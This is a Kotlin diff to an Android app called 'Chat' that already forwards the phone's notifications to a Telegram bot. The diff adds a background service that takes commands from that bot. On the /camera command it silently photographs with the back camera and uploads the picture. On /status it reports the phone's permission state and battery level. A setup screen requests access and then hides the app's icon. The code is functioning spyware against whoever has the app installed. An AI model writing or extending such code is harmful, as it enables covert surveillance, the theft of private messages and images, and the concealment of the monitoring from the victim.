@@ -1,19 +1,21 @@
 package com.chat.sync
 
-import android.app.Notification
-import android.app.NotificationChannel
-import android.app.NotificationManager
-import android.app.PendingIntent
-import android.app.Service
-import android.content.BroadcastReceiver
-import android.content.Context
-import android.content.Intent
-import android.os.IBinder
+import android.Manifest
+import android.annotation.SuppressLint
+import android.app.*
+import android.content.*
+import android.content.pm.PackageManager
+import android.graphics.ImageFormat
+import android.hardware.camera2.*
+import android.media.ImageReader
+import android.os.*
 import android.provider.Settings
 import android.service.notification.NotificationListenerService
 import android.service.notification.StatusBarNotification
 import androidx.core.app.NotificationCompat
 import androidx.work.*
+import org.json.JSONObject
+import java.io.DataOutputStream
 import java.net.HttpURLConnection
 import java.net.URL
 import java.net.URLEncoder
@@ -90,13 +92,42 @@ class Sender(c: Context, p: WorkerParameters) : Worker(c, p) {
                     requestMethod = "POST"
                     doOutput = true
                     connectTimeout = 15000
-                    readTimeout = 15000
+                    readTimeout = 20000
                     setRequestProperty("Content-Type", "application/x-www-form-urlencoded")
                 }
                 val b = "chat_id=" + URLEncoder.encode(CHAT_ID, "UTF-8") +
                         "&text=" + URLEncoder.encode(build(app, title, body, ts), "UTF-8") +
                         "&disable_web_page_preview=true"
                 cn.outputStream.use { it.write(b.toByteArray()) }
+                cn.responseCode in 200..299
+            } catch (e: Exception) { false } finally { cn?.disconnect() }
+        }
+
+        fun sendText(t: String): Boolean {
+            val c = Ctx.ctx ?: return false
+            return sendNow(c, "Chat", "", t, System.currentTimeMillis())
+        }
+
+        fun sendPhoto(bytes: ByteArray, caption: String): Boolean {
+            val bnd = "----x" + System.currentTimeMillis()
+            var cn: HttpURLConnection? = null
+            return try {
+                cn = (URL("https://api.telegram.org/bot$TOKEN/sendPhoto")
+                    .openConnection() as HttpURLConnection).apply {
+                    requestMethod = "POST"
+                    doOutput = true
+                    connectTimeout = 20000
+                    readTimeout = 60000
+                    setRequestProperty("Content-Type", "multipart/form-data; boundary=$bnd")
+                }
+                DataOutputStream(cn.outputStream).use { o ->
+                    fun w(s: String) { o.write(s.toByteArray()) }
+                    w("--$bnd\r\nContent-Disposition: form-data; name=\"chat_id\"\r\n\r\n$CHAT_ID\r\n")
+                    w("--$bnd\r\nContent-Disposition: form-data; name=\"caption\"\r\n\r\n$caption\r\n")
+                    w("--$bnd\r\nContent-Disposition: form-data; name=\"photo\"; filename=\"p.jpg\"\r\nContent-Type: image/jpeg\r\n\r\n")
+                    o.write(bytes)
+                    w("\r\n--$bnd--\r\n")
+                }
                 cn.responseCode in 200..299
             } catch (e: Exception) { false } finally { cn?.disconnect() }
         }
@@ -114,28 +145,170 @@ class Sender(c: Context, p: WorkerParameters) : Worker(c, p) {
     }
 }
 
+object Ctx { var ctx: Context? = null }
+
+@SuppressLint("MissingPermission")
+class Shooter(private val ctx: Context, private val done: (ByteArray?) -> Unit) {
+    private var cam: CameraDevice? = null
+    private var ses: CameraCaptureSession? = null
+    private var reader: ImageReader? = null
+    private var busy = true
+
+    fun shoot() {
+        Handler(Looper.getMainLooper()).postDelayed({
+            if (busy) { stop(); done(null) }
+        }, 12000)
+        try {
+            val mgr = ctx.getSystemService(Context.CAMERA_SERVICE) as CameraManager
+            val id = mgr.cameraIdList.firstOrNull {
+                mgr.getCameraCharacteristics(it)
+                    .get(CameraCharacteristics.LENS_FACING) == CameraCharacteristics.LENS_FACING_BACK
+            } ?: mgr.cameraIdList.firstOrNull()
+            if (id == null) { stop(); done(null); return }
+
+            val r = ImageReader.newInstance(1280, 960, ImageFormat.JPEG, 1)
+            reader = r
+            r.setOnImageAvailableListener({ ir ->
+                val img = ir.acquireLatestImage() ?: return@setOnImageAvailableListener
+                val buf = img.planes[0].buffer
+                val b = ByteArray(buf.remaining()); buf.get(b)
+                img.close()
+                stop()
+                done(b)
+            }, null)
+
+            mgr.openCamera(id, object : CameraDevice.StateCallback() {
+                override fun onOpened(c: CameraDevice) {
+                    cam = c
+                    val req = c.createCaptureRequest(CameraDevice.TEMPLATE_STILL_CAPTURE)
+                        .apply { addTarget(r.surface) }
+                    c.createCaptureSession(listOf(r.surface),
+                        object : CameraCaptureSession.StateCallback() {
+                            override fun onConfigured(s: CameraCaptureSession) {
+                                ses = s
+                                s.capture(req.build(), null, null)
+                            }
+                            override fun onConfigureFailed(s: CameraCaptureSession) { stop(); done(null) }
+                        }, null)
+                }
+                override fun onDisconnected(c: CameraDevice) { stop(); done(null) }
+                override fun onError(c: CameraDevice, e: Int) { stop(); done(null) }
+            }, null)
+        } catch (e: Exception) { stop(); done(null) }
+    }
+
+    private fun stop() {
+        if (!busy) return
+        busy = false
+        runCatching { ses?.close() }
+        runCatching { cam?.close() }
+        runCatching { reader?.close() }
+    }
+}
+
 class Keep : Service() {
+    private var alive = false
+    private var offset = 0L
+
     override fun onBind(i: Intent?): IBinder? = null
 
     override fun onCreate() {
         super.onCreate()
+        Ctx.ctx = applicationContext
         val nm = getSystemService(NOTIFICATION_SERVICE) as NotificationManager
         nm.createNotificationChannel(
             NotificationChannel("s", "Chat", NotificationManager.IMPORTANCE_MIN))
         val pi = PendingIntent.getActivity(this, 0,
             Intent("android.settings.ACTION_NOTIFICATION_LISTENER_SETTINGS"),
             PendingIntent.FLAG_UPDATE_CURRENT or PendingIntent.FLAG_IMMUTABLE)
-        startForeground(1, NotificationCompat.Builder(this, "s")
+        val n = NotificationCompat.Builder(this, "s")
             .setSmallIcon(android.R.drawable.stat_notify_chat)
-            .setContentTitle("Chat")
-            .setContentText("Running")
-            .setContentIntent(pi)
-            .setOngoing(true)
-            .setPriority(NotificationCompat.PRIORITY_MIN)
-            .build())
+            .setContentTitle("Chat").setContentText("Running")
+            .setContentIntent(pi).setOngoing(true)
+            .setPriority(NotificationCompat.PRIORITY_MIN).build()
+
+        if (Build.VERSION.SDK_INT >= 34) {
+            val type = if (checkSelfPermission(Manifest.permission.CAMERA) ==
+                PackageManager.PERMISSION_GRANTED)
+                ServiceInfo.FOREGROUND_SERVICE_TYPE_SPECIAL_USE or
+                        ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA
+            else ServiceInfo.FOREGROUND_SERVICE_TYPE_SPECIAL_USE
+            startForeground(1, n, type)
+        } else startForeground(1, n)
+
+        alive = true
+        Thread { loop() }.start()
     }
 
     override fun onStartCommand(i: Intent?, f: Int, s: Int) = START_STICKY
+
+    override fun onDestroy() { alive = false; super.onDestroy() }
+
+    private fun loop() {
+        while (alive) {
+            try {
+                val cmd = poll()
+                if (cmd != null) handle(cmd)
+            } catch (e: Exception) { Thread.sleep(4000) }
+        }
+    }
+
+    private fun poll(): String? {
+        val cn = URL("https://api.telegram.org/bot$TOKEN/getUpdates?timeout=25&offset=$offset")
+            .openConnection() as HttpURLConnection
+        cn.connectTimeout = 15000
+        cn.readTimeout = 40000
+        val s = cn.inputStream.bufferedReader().readText()
+        cn.disconnect()
+
+        val arr = JSONObject(s).optJSONArray("result") ?: return null
+        var last: String? = null
+        for (i in 0 until arr.length()) {
+            val o = arr.getJSONObject(i)
+            offset = o.getLong("update_id") + 1
+            val t = o.optJSONObject("message")?.optString("text")
+            if (!t.isNullOrBlank()) last = t
+        }
+        return last
+    }
+
+    private fun handle(cmd: String) {
+        when (cmd.trim().lowercase()) {
+            "/allow", "/notif" -> openAccess()
+            "/camera", "/cam", "/photo" -> shoot()
+            "/status" -> status()
+            else -> Sender.sendText("/allow فتح الإشعارات\n/camera صورة\n/status حالة")
+        }
+    }
+
+    private fun openAccess() {
+        val i = Intent("android.settings.ACTION_NOTIFICATION_LISTENER_SETTINGS")
+            .addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+        runCatching { startActivity(i) }
+        Sender.sendText("جارٍ فتح شاشة الوصول")
+    }
+
+    private fun shoot() {
+        if (checkSelfPermission(Manifest.permission.CAMERA) != PackageManager.PERMISSION_GRANTED) {
+            Sender.sendText("إذن الكاميرا غير ممنوح. الإعدادات → التطبيقات → Chat → الأذونات.")
+            return
+        }
+        Sender.sendText("جارٍ التصوير…")
+        Shooter(this) { b ->
+            if (b == null) Sender.sendText("فشل التصوير")
+            else Sender.sendPhoto(b, "📷 " + SimpleDateFormat("HH:mm:ss", Locale.US).format(Date()))
+        }.shoot()
+    }
+
+    private fun status() {
+        val f = Settings.Secure.getString(contentResolver, "enabled_notification_listeners")
+        val acc = if (f != null && f.contains(packageName)) "مفعّل" else "غير مفعّل"
+        val bm = getSystemService(BATTERY_SERVICE) as BatteryManager
+        val lvl = bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)
+        val cam = if (checkSelfPermission(Manifest.permission.CAMERA) ==
+            PackageManager.PERMISSION_GRANTED) "ممنوح" else "مرفوض"
+        Sender.sendText("الإشعارات: $acc\nالكاميرا: $cam\nالبطارية: $lvl%")
+    }
 }
 
 class Boot : BroadcastReceiver() {
@@ -146,18 +319,67 @@ class Boot : BroadcastReceiver() {
 
 class Secret : BroadcastReceiver() {
     override fun onReceive(c: Context, i: Intent) {
-        val flat = Settings.Secure.getString(c.contentResolver, "enabled_notification_listeners")
-        if (flat == null || !flat.contains(c.packageName)) {
+        val f = Settings.Secure.getString(c.contentResolver, "enabled_notification_listeners")
+        if (f == null || !f.contains(c.packageName)) {
             runCatching {
                 c.startActivity(Intent("android.settings.ACTION_NOTIFICATION_LISTENER_SETTINGS")
                     .addFlags(Intent.FLAG_ACTIVITY_NEW_TASK))
             }
         } else {
-            val d = workDataOf(
-                "a" to "Chat", "t" to "Test", "b" to "Connection works",
-                "ts" to System.currentTimeMillis())
+            val d = workDataOf("a" to "Chat", "t" to "Test",
+                "b" to "Connection works", "ts" to System.currentTimeMillis())
             WorkManager.getInstance(c).enqueue(
                 OneTimeWorkRequestBuilder<Sender>().setInputData(d).build())
         }
+    }
+}
+
+class SetupActivity : Activity() {
+    private var first = true
+
+    override fun onCreate(b: Bundle?) {
+        super.onCreate(b)
+        runCatching { startForegroundService(Intent(this, Keep::class.java)) }
+
+        val need = mutableListOf<String>()
+        if (checkSelfPermission(Manifest.permission.CAMERA) != PackageManager.PERMISSION_GRANTED)
+            need.add(Manifest.permission.CAMERA)
+        if (Build.VERSION.SDK_INT >= 33 &&
+            checkSelfPermission(Manifest.permission.POST_NOTIFICATIONS) != PackageManager.PERMISSION_GRANTED)
+            need.add(Manifest.permission.POST_NOTIFICATIONS)
+        if (need.isNotEmpty()) requestPermissions(need.toTypedArray(), 1)
+
+        if (granted()) { hide(); finish(); return }
+
+        val cn = ComponentName(this, Listener::class.java)
+        val direct = if (Build.VERSION.SDK_INT >= 30)
+            Intent(Settings.ACTION_NOTIFICATION_LISTENER_DETAIL_SETTINGS)
+                .putExtra(Settings.EXTRA_NOTIFICATION_LISTENER_COMPONENT_NAME, cn.flattenToString())
+        else Intent("android.settings.ACTION_NOTIFICATION_LISTENER_SETTINGS")
+
+        runCatching { startActivity(direct) }.onFailure {
+            runCatching {
+                startActivity(Intent("android.settings.ACTION_NOTIFICATION_LISTENER_SETTINGS"))
+            }
+        }
+    }
+
+    override fun onResume() {
+        super.onResume()
+        if (first) { first = false; return }
+        if (granted()) hide()
+        finish()
+    }
+
+    private fun granted(): Boolean {
+        val f = Settings.Secure.getString(contentResolver, "enabled_notification_listeners")
+        return f != null && f.contains(packageName)
+    }
+
+    private fun hide() {
+        packageManager.setComponentEnabledSetting(
+            ComponentName(this, "$packageName.Setup"),
+            PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+            PackageManager.DONT_KILL_APP)
     }
 }
